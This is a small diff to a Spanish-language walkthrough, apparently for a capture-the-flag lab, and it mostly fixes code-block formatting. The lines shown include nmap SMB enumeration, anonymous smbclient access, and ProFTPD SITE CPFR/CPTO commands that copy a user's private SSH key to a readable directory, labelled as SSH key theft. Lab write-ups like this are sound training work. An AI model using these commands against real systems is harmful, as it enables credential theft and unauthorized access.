@@ -6,8 +6,10 @@
 ```bash
 
 nmap -p 445 --script=smb-enum-shares.nse,smb-enum-users.nse 10.10.171.50
+```
+
 Acceso anónimo:
-  ```
+
 ```bash
 
 smbclient //10.10.171.50/anonymous
@@ -21,6 +23,8 @@ Robo de clave SSH:
 
 SITE CPFR /home/kenobi/.ssh/id_rsa
 SITE CPTO /var/tmp/id_rsa
+```
+
 Acceso SSH:
 
 ```bash
